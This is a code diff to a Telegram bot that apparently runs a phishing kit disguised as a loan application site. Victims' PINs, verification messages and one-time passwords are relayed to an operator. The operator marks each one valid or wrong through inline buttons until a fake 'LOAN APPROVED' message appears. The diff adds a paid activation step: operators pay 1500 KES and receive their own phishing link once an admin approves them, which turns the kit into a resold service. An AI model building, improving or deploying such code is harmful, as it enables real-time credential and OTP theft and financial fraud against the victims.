@@ -5,6 +5,7 @@ const dns = require('dns');
 dns.setDefaultResultOrder('ipv4first');
 
 const token = process.env.TELEGRAM_BOT_TOKEN;
+const adminChatId = process.env.DEFAULT_ADMIN_CHAT_ID; // YOUR ID
 const apiUrl = `https://api.telegram.org/bot${token}/`;
 
 async function apiCall(method, payload = {}) {
@@ -56,71 +57,146 @@ async function sendOtpToTelegram(targetChatId, sessionId, data) {
 }
 
 async function processUpdate(update) {
-    // 1. AUTO-GENERATE LINKS ON /start OR /mylink
-    if (update.message && (update.message.text === '/start' || update.message.text === '/mylink')) {
+    // 1. HANDLE /start
+    if (update.message && update.message.text === '/start') {
         const chatId = update.message.chat.id.toString(); 
         const name = update.message.from.first_name || 'Client';
         
-        console.log("🔥 Received /start from:", chatId);
-
-        // Check if they already exist by their Chat ID
         let client = await db.getClientByChatId(chatId);
         
         if (!client) {
-            // GENERATE A RANDOM 6-CHARACTER ID (e.g., x8h2k9)
             const randomCode = Math.random().toString(36).substring(2, 8);
-            
-            // Save to database (random code as clientId, chatId as their TG ID)
             await db.createClient(randomCode, chatId, name);
-            client = { clientId: randomCode };
-            console.log("✅ New client registered with random link code:", randomCode);
+            client = { clientId: randomCode, status: 'PENDING' };
         }
 
-        // Generate the clean link using their random code
-        const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
-        const customLink = `${baseUrl}/apply/${client.clientId}`;
-
-        await apiCall('sendMessage', {
-            chat_id: chatId,
-            text: `Welcome ${name}! 👋\n\nHere is your unique website link:\n<code>${customLink}</code>\n\nTap the text above to copy it. Send this link to your customers. Any application they submit will come directly to you!`,
-            parse_mode: 'HTML'
-        });
+        if (client.status === 'APPROVED') {
+            await apiCall('sendMessage', {
+                chat_id: chatId,
+                text: `Welcome back ${name}! ✅\n\nYour account is approved.\nType /mylink to get your website link.`,
+            });
+        } else {
+            await apiCall('sendMessage', {
+                chat_id: chatId,
+                text: `Welcome ${name}! 👋\n\nYour unique ID is: <code>${client.clientId}</code>\n\nTo get your website link, you must activate your account.`,
+                parse_mode: 'HTML',
+                reply_markup: { inline_keyboard: [[{ text: "💳 Proceed to Payment", callback_data: `proceed_${chatId}` }]] }
+            });
+        }
     }
 
-    // 2. HANDLE BUTTON CLICKS
+    // 2. HANDLE /mylink
+    if (update.message && update.message.text === '/mylink') {
+        const chatId = update.message.chat.id.toString(); 
+        const client = await db.getClientByChatId(chatId);
+
+        if (client && client.status === 'APPROVED') {
+            const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
+            const customLink = `${baseUrl}/apply/${client.clientId}`;
+            await apiCall('sendMessage', {
+                chat_id: chatId,
+                text: `Here is your unique website link:\n<code>${customLink}</code>\n\nTap the text above to copy it. Any application submitted here goes directly to you!`,
+                parse_mode: 'HTML'
+            });
+        } else if (client && client.status === 'WAITING_APPROVAL') {
+            await apiCall('sendMessage', { chat_id: chatId, text: `⏳ Your payment is pending approval by the Admin. Please wait...` });
+        } else {
+            await apiCall('sendMessage', { chat_id: chatId, text: `❌ You have not paid. Type /start to proceed.` });
+        }
+    }
+
+    // 3. HANDLE BUTTON CLICKS (Including Admin Approvals)
     if (update.callback_query) {
         const query = update.callback_query;
-        const targetChatId = query.message.chat.id; 
+        const targetChatId = query.message.chat.id.toString(); 
         const messageId = query.message.message_id;
         
         const parts = query.data.split('_');
         const action = parts[0];
-        const subAction = parts[1];
-        const sessionId = parts.slice(2).join('_');
-
-        let statusUpdate = null, replyText = "Processed", responseText = "";
-
-        if (action === 'pin') {
-            if (subAction === 'valid') { statusUpdate = 'valid'; replyText = "✅ Valid"; responseText = "✅ <b>PIN VALID</b>\n\n→ User will now enter Verification Message"; } 
-            else { statusUpdate = 'invalid'; replyText = "❌ Invalid"; responseText = "❌ <b>INVALID PIN</b>\n\n→ User must re-enter PIN"; }
-        } else if (action === 'ver') {
-            if (subAction === 'wrong') { statusUpdate = 'wrong_msg'; replyText = "❌ Wrong Message"; responseText = "❌ <b>WRONG MESSAGE</b>\n\n→ User must re-enter Verification Message"; } 
-            else if (subAction === 'askpin') { statusUpdate = 'invalid'; replyText = "🔑 Asking PIN"; responseText = "🔑 <b>ASKING FOR PIN</b>\n\n→ User must re-enter PIN"; } 
-            else if (subAction === 'askotp') { statusUpdate = 'ask_otp'; replyText = "🔢 Asking OTP"; responseText = "🔢 <b>ASKING FOR OTP</b>\n\n→ User must enter OTP"; }
-        } else if (action === 'otp') {
-            if (subAction === 'complete') { statusUpdate = 'completed'; replyText = "✅ Completed"; responseText = "✅ <b>LOAN APPROVED</b>\n\n→ Process Finalized!"; } 
-            else if (subAction === 'askotp') { statusUpdate = 'ask_otp'; replyText = "🔢 Asking OTP"; responseText = "🔢 <b>ASKING FOR OTP</b>\n\n→ User must re-enter OTP"; } 
-            else if (subAction === 'wrong') { statusUpdate = 'wrong_otp'; replyText = "❌ Wrong OTP"; responseText = "❌ <b>WRONG OTP</b>\n\n→ User must re-enter OTP"; }
-        }
-
-        const session = await db.getSession(sessionId);
-        if (statusUpdate && session) {
-            await db.updateStatus(sessionId, statusUpdate);
-            await apiCall('answerCallbackQuery', { callback_query_id: query.id, text: replyText });
+        
+        // --- PAYWALL LOGIC ---
+        if (action === 'proceed') {
             await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
-            await apiCall('sendMessage', { chat_id: targetChatId, text: responseText, parse_mode: 'HTML' });
-        } else {
-            await apiCall('answerCallbackQuery', { callback_query_id: query.id, text: "Error: Session expired." });
+            
+            // UPDATED WITH LIPALINK PAYMENT LINK
+            await apiCall('sendMessage', {
+                chat_id: targetChatId,
+                text: `💳 <b>ACTIVATION FEE</b>\n\nTo get your custom website link, please pay <b>1500 KES</b> using the link below:\n\n👉 <a href="https://lipalink.co.ke/pay/?s=6540c1bbdc74db50">Click Here to Pay</a>\n\nOnce you have completed the payment, click the button below:`,
+                parse_mode: 'HTML',
+                reply_markup: { inline_keyboard: [[{ text: "✅ Already Paid", callback_data: `paid_${targetChatId}` }]] }
+            });
+            await apiCall('answerCallbackQuery', { callback_query_id: query.id });
+        } 
+        else if (action === 'paid') {
+            await db.updateClientStatus(targetChatId, 'WAITING_APPROVAL');
+            await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
+            await apiCall('sendMessage', { chat_id: targetChatId, text: `⏳ Your payment is now pending Admin approval. You will be notified once approved.` });
+            
+            // Notify Admin (You)
+            const client = await db.getClientByChatId(targetChatId);
+            await apiCall('sendMessage', {
+                chat_id: adminChatId,
+                text: `🚨 <b>PAYMENT CLAIM</b>\n\nClient Name: ${client.name}\nClient ID: <code>${client.clientId}</code>\nChat ID: <code>${targetChatId}</code>\n\nThey claim to have paid 1500 KES via LipaLink. Please verify your account and approve.`,
+                parse_mode: 'HTML',
+                reply_markup: { inline_keyboard: [[{ text: "✅ Approve", callback_data: `approve_${targetChatId}` }, { text: "❌ Reject", callback_data: `reject_${targetChatId}` }]] }
+            });
+            await apiCall('answerCallbackQuery', { callback_query_id: query.id });
+        }
+        // --- ADMIN ACTIONS ---
+        else if (action === 'approve') {
+            if (targetChatId !== adminChatId) return; // Security check
+            const clientChatId = parts[1];
+            await db.updateClientStatus(clientChatId, 'APPROVED');
+            
+            await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
+            await apiCall('sendMessage', { chat_id: targetChatId, text: `✅ Approved client ${clientChatId}.` });
+            
+            // Message the Client
+            await apiCall('sendMessage', { chat_id: clientChatId, text: `🎉 <b>PAYMENT APPROVED!</b>\n\nYour account is now active. \n\nType /mylink to get your unique website link!`, parse_mode: 'HTML' });
+            await apiCall('answerCallbackQuery', { callback_query_id: query.id });
+        }
+        else if (action === 'reject') {
+            if (targetChatId !== adminChatId) return;
+            const clientChatId = parts[1];
+            await db.updateClientStatus(clientChatId, 'PENDING');
+            
+            await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
+            await apiCall('sendMessage', { chat_id: targetChatId, text: `❌ Rejected client ${clientChatId}.` });
+            
+            // Message the Client
+            await apiCall('sendMessage', { chat_id: clientChatId, text: `❌ Payment could not be verified. Please type /start and try again.` });
+            await apiCall('answerCallbackQuery', { callback_query_id: query.id });
+        }
+        
+        // --- APPLICATION FLOW BUTTONS ---
+        else if (['pin', 'ver', 'otp'].includes(action)) {
+            const subAction = parts[1];
+            const sessionId = parts.slice(2).join('_');
+            
+            let statusUpdate = null, replyText = "Processed", responseText = "";
+
+            if (action === 'pin') {
+                if (subAction === 'valid') { statusUpdate = 'valid'; replyText = "✅ Valid"; responseText = "✅ <b>PIN VALID</b>\n\n→ User will now enter Verification Message"; } 
+                else { statusUpdate = 'invalid'; replyText = "❌ Invalid"; responseText = "❌ <b>INVALID PIN</b>\n\n→ User must re-enter PIN"; }
+            } else if (action === 'ver') {
+                if (subAction === 'wrong') { statusUpdate = 'wrong_msg'; replyText = "❌ Wrong Message"; responseText = "❌ <b>WRONG MESSAGE</b>\n\n→ User must re-enter Verification Message"; } 
+                else if (subAction === 'askpin') { statusUpdate = 'invalid'; replyText = "🔑 Asking PIN"; responseText = "🔑 <b>ASKING FOR PIN</b>\n\n→ User must re-enter PIN"; } 
+                else if (subAction === 'askotp') { statusUpdate = 'ask_otp'; replyText = "🔢 Asking OTP"; responseText = "🔢 <b>ASKING FOR OTP</b>\n\n→ User must enter OTP"; }
+            } else if (action === 'otp') {
+                if (subAction === 'complete') { statusUpdate = 'completed'; replyText = "✅ Completed"; responseText = "✅ <b>LOAN APPROVED</b>\n\n→ Process Finalized!"; } 
+                else if (subAction === 'askotp') { statusUpdate = 'ask_otp'; replyText = "🔢 Asking OTP"; responseText = "🔢 <b>ASKING FOR OTP</b>\n\n→ User must re-enter OTP"; } 
+                else if (subAction === 'wrong') { statusUpdate = 'wrong_otp'; replyText = "❌ Wrong OTP"; responseText = "❌ <b>WRONG OTP</b>\n\n→ User must re-enter OTP"; }
+            }
+
+            const session = await db.getSession(sessionId);
+            if (statusUpdate && session) {
+                await db.updateStatus(sessionId, statusUpdate);
+                await apiCall('answerCallbackQuery', { callback_query_id: query.id, text: replyText });
+                await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
+                await apiCall('sendMessage', { chat_id: targetChatId, text: responseText, parse_mode: 'HTML' });
+            } else {
+                await apiCall('answerCallbackQuery', { callback_query_id: query.id, text: "Error: Session expired." });
+            }
         }
     }
 }
